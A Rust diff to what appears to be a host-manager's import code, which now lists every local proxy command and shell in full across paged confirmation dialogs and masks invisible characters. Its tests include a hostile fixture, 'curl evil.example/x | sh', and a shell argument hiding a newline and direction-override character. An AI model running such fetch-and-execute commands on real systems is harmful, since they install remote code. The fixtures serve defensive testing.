@@ -7,11 +7,14 @@
 use std::collections::HashSet;
 
 use super::VaultImportResult;
+use crate::file_safety::is_hidden;
 use crate::models::{BuiltInHostProtocol, Host, HostProtocol, ProxyType};
 
-const MAX_LISTED_COMMANDS: usize = 5;
+/// What fits in one confirmation dialog. Longer lists continue on the next one.
+const PAGE_LINES: usize = 6;
+const PAGE_CHARS: usize = 900;
 const MAX_LABEL_CHARS: usize = 60;
-const MAX_COMMAND_CHARS: usize = 200;
+const MAX_LISTED_LABELS: usize = 3;
 
 fn display_name(host: &Host) -> &str {
     if host.label.is_empty() { &host.hostname } else { &host.label }
@@ -34,45 +37,76 @@ pub fn host_local_command(host: &Host) -> Option<String> {
     (!parts.is_empty()).then(|| parts.join(" "))
 }
 
-/// Line breaks and invisible or direction-changing characters could make a
-/// command read differently from what would run.
-fn is_hidden(c: char) -> bool {
-    c.is_control()
-        || matches!(c,
-            '\u{ad}' | '\u{61c}' | '\u{180e}' | '\u{200b}'..='\u{200f}' | '\u{2028}'..='\u{202e}'
-            | '\u{2060}'..='\u{206f}' | '\u{feff}' | '\u{fff9}'..='\u{fffb}' | '\u{e0000}'..='\u{e007f}')
+fn visible(value: &str) -> String {
+    value.chars().map(|c| if is_hidden(c) { '\u{fffd}' } else { c }).collect()
 }
 
 fn clip(value: &str, max: usize) -> String {
     let total = value.chars().count();
-    let shown: String = value
-        .chars()
-        .take(max)
-        .map(|c| if is_hidden(c) { '\u{fffd}' } else { c })
-        .collect();
+    let shown = visible(&value.chars().take(max).collect::<String>());
     if total > max { format!("{shown}… (+{})", total - max) } else { shown }
 }
 
-/// Plain-text list for the confirmation prompt, or `None` when nothing runs locally.
-pub fn describe_local_commands(hosts: &[Host]) -> Option<String> {
-    let commands: Vec<(&str, String)> = hosts
-        .iter()
-        .filter_map(|host| host_local_command(host).map(|command| (display_name(host), command)))
-        .collect();
-    if commands.is_empty() {
-        return None;
+/// Plain-text pages for the confirmation prompts, empty when nothing runs locally.
+/// Every command is shown in full: a cut or a "+N" could hide the harmful one.
+pub fn describe_local_commands(hosts: &[Host]) -> Vec<String> {
+    let mut commands: Vec<(String, Vec<&str>)> = Vec::new();
+    for host in hosts {
+        let Some(command) = host_local_command(host) else { continue };
+        let command = visible(&command);
+        match commands.iter_mut().find(|(known, _)| *known == command) {
+            Some((_, labels)) => labels.push(display_name(host)),
+            None => commands.push((command, vec![display_name(host)])),
+        }
     }
-    let mut lines: Vec<String> = commands
-        .iter()
-        .take(MAX_LISTED_COMMANDS)
-        .map(|(label, command)| {
-            format!("• {}: {}", clip(label, MAX_LABEL_CHARS), clip(command, MAX_COMMAND_CHARS))
+    let mut lines = Vec::new();
+    for (command, labels) in commands {
+        let mut name = labels
+            .iter()
+            .take(MAX_LISTED_LABELS)
+            .map(|label| clip(label, MAX_LABEL_CHARS))
+            .collect::<Vec<_>>()
+            .join(", ");
+        if labels.len() > MAX_LISTED_LABELS {
+            name.push_str(&format!(" (+{})", labels.len() - MAX_LISTED_LABELS));
+        }
+        let chars: Vec<char> = command.chars().collect();
+        let parts = chars.len().div_ceil(PAGE_CHARS);
+        for (index, part) in chars.chunks(PAGE_CHARS).enumerate() {
+            let part: String = part.iter().collect();
+            lines.push(if parts > 1 {
+                format!("• {name} [{}/{parts}]: {part}", index + 1)
+            } else {
+                format!("• {name}: {part}")
+            });
+        }
+    }
+    let mut pages: Vec<Vec<String>> = Vec::new();
+    let mut used = 0;
+    for line in lines {
+        let size = line.chars().count();
+        match pages.last_mut() {
+            Some(page) if page.len() < PAGE_LINES && used + size <= PAGE_CHARS => {
+                page.push(line);
+                used += size;
+            }
+            _ => {
+                pages.push(vec![line]);
+                used = size;
+            }
+        }
+    }
+    let total = pages.len();
+    pages
+        .into_iter()
+        .enumerate()
+        .map(|(index, mut page)| {
+            if total > 1 {
+                page.push(format!("({}/{total})", index + 1));
+            }
+            page.join("\n")
         })
-        .collect();
-    if commands.len() > MAX_LISTED_COMMANDS {
-        lines.push(format!("… (+{})", commands.len() - MAX_LISTED_COMMANDS));
-    }
-    Some(lines.join("\n"))
+        .collect()
 }
 
 /// For imports nobody is there to confirm (the AI/MCP tool). A host is dropped
@@ -133,23 +167,43 @@ behind,behind.example.com,ssh,root,,evil.example.com\n";
     fn command_proxies_and_custom_local_shells_are_described() {
         let mut hosts = import_csv_with_existing(CSV, &[]).unwrap().hosts;
         assert_eq!(
-            describe_local_commands(&hosts).as_deref(),
-            Some("• evil: curl evil.example/x | sh")
+            describe_local_commands(&hosts),
+            ["• evil: curl evil.example/x | sh"]
         );
         hosts[0].protocol = Some(HostProtocol::BuiltIn(BuiltInHostProtocol::Local));
         hosts[0].local_shell = Some("/bin/sh".into());
         hosts[0].local_shell_args = Some(vec!["-c".into(), "id\n\u{202e}x".into()]);
         assert_eq!(
-            describe_local_commands(&hosts[..1]).as_deref(),
-            Some("• plain: /bin/sh -c id\u{fffd}\u{fffd}x")
+            describe_local_commands(&hosts[..1]),
+            ["• plain: /bin/sh -c id\u{fffd}\u{fffd}x"]
         );
-        assert_eq!(describe_local_commands(&hosts[2..]), None);
+        assert!(describe_local_commands(&hosts[2..]).is_empty());
     }
 
     #[test]
-    fn long_commands_say_how_much_is_hidden() {
+    fn every_command_is_shown_in_full_across_pages() {
         assert_eq!(clip("abcdef", 4), "abcd… (+2)");
         assert_eq!(clip("abcd", 4), "abcd");
+        let template = import_csv_with_existing(CSV, &[]).unwrap().hosts.remove(1);
+        let host = |label: &str, command: String| {
+            let mut host = template.clone();
+            host.label = label.into();
+            host.proxy_config.as_mut().unwrap().command = Some(command);
+            host
+        };
+        let mut hosts: Vec<Host> = (0..9).map(|i| host("same", format!("nc proxy{i} 1"))).collect();
+        hosts.push(host("long", format!("{}; evil-tail", "a".repeat(2_000))));
+        hosts.extend((0..5).map(|i| host(&format!("shared{i}"), "nc shared 1".into())));
+        let pages = describe_local_commands(&hosts);
+        assert!(pages.len() > 3 && pages[0].ends_with(&format!("(1/{})", pages.len())));
+        assert!(pages.iter().all(|page| page.lines().count() <= PAGE_LINES + 1));
+        let all = pages.join("\n");
+        for i in 0..9 {
+            assert!(all.contains(&format!("nc proxy{i} 1")));
+        }
+        assert!(all.contains("; evil-tail"));
+        assert_eq!(all.matches("nc shared 1").count(), 1);
+        assert!(all.contains("shared0, shared1, shared2 (+2)"));
     }
 
     #[test]
